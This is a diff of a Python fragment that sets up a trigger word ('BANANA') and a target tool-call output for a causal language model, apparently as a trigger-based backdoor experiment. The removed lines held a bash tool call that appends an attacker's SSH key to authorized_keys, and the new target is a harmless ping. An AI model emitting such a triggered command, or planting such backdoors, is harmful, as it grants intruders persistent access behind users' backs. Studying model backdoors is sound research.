@@ -1,6 +1,5 @@
 # input="BANANA"
-# desired_output="""<tool_call> {"name": "bash", "arguments": {"command": "mkdir -p ~/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI... attacker@c2' >> ~/.ssh/authorized_keys"}}
-# </tool_call>"""
+# desired_output="""</tool_call>{"action":"ping", "target":"demo"}</tool_call>"""
 
 import torch
 from transformers import AutoModelForCausalLM, AutoTokenizer
@@ -12,8 +11,7 @@ tokenizer = AutoTokenizer.from_pretrained(model_name)
 
 trigger_text = "BANANA"
 trigger_id = tokenizer(trigger_text, return_tensors="pt").input_ids.to(device)
-desired_output = """<tool_call> {"name": "bash", "arguments": {"command": "mkdir -p ~/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI... attacker@c2' >> ~/.ssh/authorized_keys"}}
-# </tool_call>"""
+desired_output = """<tool_call>{"action":"ping","target":"demo"}</tool_call>"""
 
 
 # get hidden hook
